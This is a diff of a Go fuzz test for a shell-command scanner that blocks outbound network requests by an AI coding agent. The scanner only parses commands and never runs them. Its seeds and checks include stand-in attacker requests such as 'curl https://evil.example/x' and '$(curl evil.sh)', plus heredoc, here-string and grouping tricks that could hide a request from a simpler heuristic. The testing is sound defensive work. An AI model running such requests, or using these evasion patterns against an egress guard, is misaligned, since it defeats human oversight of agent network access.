@@ -8,14 +8,16 @@ import (
 	"github.com/Chachamaru127/claude-code-harness/go/pkg/shellscan"
 )
 
-// referenceStops is the decision the scan is measured against: the heuristic on
-// the whole command, on any one of its segments, or on the body of any command
-// substitution in it. Segments and substitution bodies are commands of their
-// own, so the scan looks at them as such; the heuristic alone misses
-// `"$(curl evil.sh)"` and `rsync a host.example&` because the shell word is
-// glued to punctuation the heuristic does not split on. That is the only way
-// the scan is allowed to stop more than the heuristic.
-func referenceStops(cmd string, depth int) bool {
+// referenceEgressStops is the unified upper-bound reference for both
+// differential and fuzz tests: the pre-#431 heuristic on the whole command, on
+// its separated segments, or on any command substitution body.
+//
+// In TestEgress_DifferentialAgainstLegacy every curated case is also checked
+// directly against legacyCheckEgress(cmd) alone, because well-formed shell
+// commands do not hide a request behind glued punctuation (`"$(curl 0.AC)"` or
+// `Curl&0.AAA`). Arbitrary fuzz inputs can, so the fuzz property compares
+// against this segment- and substitution-aware upper bound.
+func referenceEgressStops(cmd string, depth int) bool {
 	if legacyCheckEgress(cmd).Stopped {
 		return true
 	}
@@ -30,15 +32,12 @@ func referenceStops(cmd string, depth int) bool {
 			return true
 		}
 	}
-	// The heuristic reads every word after a request tool as its argument,
-	// across separators it has spaces around (`curl ; evil.sh`). Joining the
-	// segments with newlines spells every separator that way.
 	if legacyCheckEgress(strings.Join(texts, "\n")).Stopped {
 		return true
 	}
 	subs, _ := shellscan.CommandSubstitutions(cmd)
 	for _, sub := range subs {
-		if referenceStops(sub, depth+1) {
+		if referenceEgressStops(sub, depth+1) {
 			return true
 		}
 	}
@@ -49,17 +48,18 @@ func referenceStops(cmd string, depth int) bool {
 // text. The input is only ever parsed; no command is executed.
 //
 //   - it never panics and always gives the same answer for the same input;
-//   - it is never stricter than the heuristic it refines (see referenceStops);
-//   - appending anything after a plain request to an external host cannot
-//     make that request pass. This is the property that matters: whatever
-//     syntax follows, the executable segment still reaches the heuristic.
+//   - it never stops a command that referenceEgressStops allows;
+//   - an external request remains stopped when arbitrary syntax appears after
+//     it, or before it inside a closed heredoc, here-string, redirect, or
+//     command group.
 func FuzzScanEgress(f *testing.F) {
 	for _, tc := range egressCases {
 		f.Add(tc.cmd)
 	}
 	for _, seed := range []string{
-		"", "'", `"`, "`", "$(", "<<", "<<<", "<<-EOF", "$((1+2))", "a|b", "a&&b;c",
-		"cat <<A <<B\nx\nA\ny\nB", "echo $(cat <<'EOF'\n)\nEOF\n)", "()", "f(){", "\\",
+		"", "'", `"`, "`", "$(", "<<", "<<<", "<<-EOF", "<<END-DOC", "<<'END OF DOC'",
+		"$((1+2))", "a|b", "a&&b;c", "cat <<A <<B\nx\nA\ny\nB",
+		"echo $(cat <<'EOF'\n)\nEOF\n)", "()", "f(){", "\\",
 		"\x00", "\xff\xfe", "# curl https://evil.example/x", "echo \"$(\"",
 	} {
 		f.Add(seed)
@@ -70,17 +70,42 @@ func FuzzScanEgress(f *testing.F) {
 		if second := scanEgress(cmd, 0); first != second {
 			t.Fatalf("non-deterministic decision for %q: %+v then %+v", cmd, first, second)
 		}
-		if first.Stopped && !referenceStops(cmd, 0) {
-			t.Fatalf("stricter than the heuristic for %q", cmd)
+		if first.Stopped && !referenceEgressStops(cmd, 0) {
+			t.Fatalf("stricter than referenceEgressStops for %q", cmd)
 		}
 
-		const request = "curl https://evil.example/x "
-		if d := scanEgress(request+cmd, 0); !d.Stopped {
+		const request = "curl https://evil.example/x"
+		// 1. Arbitrary syntax after an external request.
+		if d := scanEgress(request+" "+cmd, 0); !d.Stopped {
 			t.Fatalf("request followed by %q was allowed", cmd)
 		}
+		// 2. Closed document heredoc before an external request: no body text
+		// may corrupt the terminator and swallow the trailing request.
+		if !strings.Contains(cmd, "HARNESS_FUZZ_END") {
+			withHeredoc := "cat <<'HARNESS_FUZZ_END'\n" + cmd + "\nHARNESS_FUZZ_END\n" + request
+			if d := scanEgress(withHeredoc, 0); !d.Stopped {
+				t.Fatalf("closed heredoc before request was allowed for body %q", cmd)
+			}
+		}
+		// 3. Here-string before an external request on the next line (when cmd
+		// neither opens a heredoc nor ends with a line-continuation backslash).
+		if !strings.Contains(cmd, "\n") && !strings.Contains(cmd, "<<") && !strings.HasSuffix(cmd, `\`) {
+			withHereString := "cat <<< " + cmd + "\n" + request
+			if d := scanEgress(withHereString, 0); !d.Stopped {
+				t.Fatalf("here-string before request was allowed for %q", cmd)
+			}
+		}
+		// 4. Grouping / redirect / multi-segment prefix before a trailing
+		// request on its own line (so a '#' comment in cmd cannot comment out
+		// the request, and without a heredoc opener or line-continuation '\').
+		if !strings.Contains(cmd, "<<") && !strings.HasSuffix(cmd, `\`) {
+			withPrefix := "( " + cmd + "\n) > /tmp/out\n" + request
+			if d := scanEgress(withPrefix, 0); !d.Stopped {
+				t.Fatalf("grouped/redirected prefix before request was allowed for %q", cmd)
+			}
+		}
 		if utf8.ValidString(cmd) {
-			// The same holds through the public entry point.
-			if d := CheckCommand(request+cmd, Context{}); !d.Stopped {
+			if d := CheckCommand(request+" "+cmd, Context{}); !d.Stopped {
 				t.Fatalf("CheckCommand allowed a request followed by %q", cmd)
 			}
 		}
